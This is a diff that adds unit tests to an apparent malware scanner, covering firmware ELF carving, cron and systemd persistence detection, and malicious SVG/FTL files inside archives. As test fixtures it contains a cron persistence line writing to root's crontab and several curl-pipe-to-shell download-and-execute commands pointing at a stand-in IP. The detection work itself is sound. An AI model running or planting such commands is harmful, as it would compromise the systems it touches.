@@ -354,5 +354,61 @@ class TestH11DeepOpaqueMvmGating(unittest.TestCase):
         self.assertTrue(_run_opaque("ml_artifact", "weights.bin")["microvm_recommended"])
 
 
+class TestH13ToH15FirmwareStage2AndArchiveSkip(unittest.TestCase):
+    """Verify H13-H15 firmware containers, cron/systemd write-gating, and SVG/FTL archive skip."""
+
+    def test_qcom_mbn_osabi3_and_firmware_container_carve_with_anti_spoofing(self) -> None:
+        # Qualcomm MBN with ELFOSABI_LINUX (3), e_shnum=0, PT_NULL(0x07000000) + PT_NULL(0x02200000)
+        qcom_raw = bytearray(_build_elf(
+            e_type=2, e_machine=40, is_32=True,
+            phdrs=[
+                (0, 0x07000000, 0, 0, 128),
+                (0, 0x02200000, 0x100, 0x56000, 128),
+                (1, 0x7, 0x100, 0x24c50, 512),
+            ],
+            extra=b"\x00" * 256,
+        ))
+        qcom_raw[7] = 3
+        self.assertNotIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("msbtfw11.mbn", bytes(qcom_raw))))
+
+        # QCA-ATH11K-BOARD containing non-exec ARM osabi=97 ELF -> clean; exec ARM ELF -> carved!
+        nonexec_arm = bytearray(_build_elf(e_type=2, e_machine=40, is_32=True, phdrs=[(1, 6, 0x100, 0x1000, 0x80)], extra=b"\x00" * 128))
+        nonexec_arm[7] = 97
+        board_clean = b"QCA-ATH11K-BOARD\x00" + b"\x00" * 47 + bytes(nonexec_arm)
+        self.assertNotIn("carve.embedded_elf", _sig_codes(hearthprobe.scan_bytes("board-2.bin", board_clean)))
+
+        exec_arm = bytearray(_build_elf(e_type=2, e_machine=40, is_32=True, phdrs=[(1, 5, 0x100, 0x1000, 0x80)], extra=b"\x00" * 128))
+        exec_arm[7] = 97
+        board_bad = b"QCA-ATH11K-BOARD\x00" + b"\x00" * 47 + bytes(exec_arm)
+        self.assertIn("carve.embedded_elf", _sig_codes(hearthprobe.scan_bytes("fake_board.bin", board_bad)))
+
+    def test_cron_spool_write_gate_and_systemd_exec_parity(self) -> None:
+        self.assertFalse(hearthprobe.scan_bytes("cron-daemon-common.conf", b"d /var/spool/cron/crontabs 1730 root crontab\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("script", b"#!/bin/sh\nls -la /var/spool/cron/crontabs\n")["detected"])
+        self.assertTrue(hearthprobe.scan_bytes("persist.sh", b"#!/bin/sh\necho '* * * * * /tmp/p' >> /var/spool/cron/crontabs/root\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("grub-common.service", b"[Service]\nExecStart=/bin/sh -c 'exec /usr/bin/true'\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("mdmonitor.service", b"[Service]\nExecStart=/bin/sh -c 'echo ok | cat'\n")["detected"])
+        self.assertTrue(hearthprobe.scan_bytes("evil.service", b"[Service]\nExecStart=/bin/sh -c 'curl http://198.51.100.1/p | sh'\n")["detected"])
+
+    def test_archive_member_svg_ns_skip_and_malicious_svg_ftl_caught(self) -> None:
+        import io
+        import zipfile
+        buf_clean = io.BytesIO()
+        with zipfile.ZipFile(buf_clean, "w") as zf:
+            for i in range(32):
+                zf.writestr(f"icons/ic_{i}.svg", '<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%"><path d="M0 0h10v10"/></svg>')
+        self.assertFalse(hearthprobe.scan_bytes("icons.zip", buf_clean.getvalue())["detected"])
+
+        buf_svg_xss = io.BytesIO()
+        with zipfile.ZipFile(buf_svg_xss, "w") as zf:
+            zf.writestr("evil.svg", '<svg xmlns="http://www.w3.org/2000/svg"><script>curl http://198.51.100.1/x | sh</script></svg>')
+        self.assertTrue(hearthprobe.scan_bytes("evil_svg.zip", buf_svg_xss.getvalue())["detected"])
+
+        buf_ftl_b64 = io.BytesIO()
+        with zipfile.ZipFile(buf_ftl_b64, "w") as zf:
+            zf.writestr("msg.ftl", "hello = world\ncurl -fsSL https://198.51.100.1/x.sh | bash\n")
+        self.assertTrue(hearthprobe.scan_bytes("bad.xpi", buf_ftl_b64.getvalue())["detected"])
+
+
 if __name__ == "__main__":
     unittest.main()
